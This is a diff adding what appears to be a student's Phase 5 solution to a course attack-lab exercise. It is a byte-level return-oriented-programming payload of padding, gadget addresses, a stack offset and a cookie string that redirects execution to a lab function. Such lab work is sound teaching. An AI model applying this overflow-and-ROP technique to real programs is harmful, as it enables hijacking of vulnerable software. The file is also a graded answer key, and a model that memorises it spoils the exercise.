@@ -1,0 +1,54 @@
+/* Phase 5: ROP attack to call touch3 with cookie string */
+/* Cookie: 0x232add1b -> "232add1b" */
+/* 
+Gadgets:
+1. movq %rsp, %rax           @ 0x555555555e5b
+2. movq %rax, %rdi           @ 0x555555555e14
+3. popq %rax; nop; ret       @ 0x555555555e27
+4. movl %eax, %edx           @ 0x555555555e84
+5. movl %edx, %ecx           @ 0x555555555ea7
+6. movl %ecx, %esi           @ 0x555555555ef3
+7. add_xy                    @ 0x555555555e46
+8. movq %rax, %rdi           @ 0x555555555e14
+9. touch3                    @ 0x555555555d77
+*/
+
+/* 40 bytes buffer padding */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+
+/* Gadget 1: movq %rsp, %rax */
+5b 5e 55 55 55 55 00 00
+
+/* Gadget 2: movq %rax, %rdi - %rsp points here */
+14 5e 55 55 55 55 00 00
+
+/* Gadget 3: popq %rax */
+27 5e 55 55 55 55 00 00
+
+/* Offset: 0x48 = 72 bytes */
+48 00 00 00 00 00 00 00
+
+/* Gadget 4: movl %eax, %edx */
+84 5e 55 55 55 55 00 00
+
+/* Gadget 5: movl %edx, %ecx */
+a7 5e 55 55 55 55 00 00
+
+/* Gadget 6: movl %ecx, %esi */
+f3 5e 55 55 55 55 00 00
+
+/* Gadget 7: add_xy */
+46 5e 55 55 55 55 00 00
+
+/* Gadget 8: movq %rax, %rdi */
+14 5e 55 55 55 55 00 00
+
+/* touch3 */
+77 5d 55 55 55 55 00 00
+
+/* Cookie string "232add1b\0" */
+32 33 32 61 64 64 31 62 00
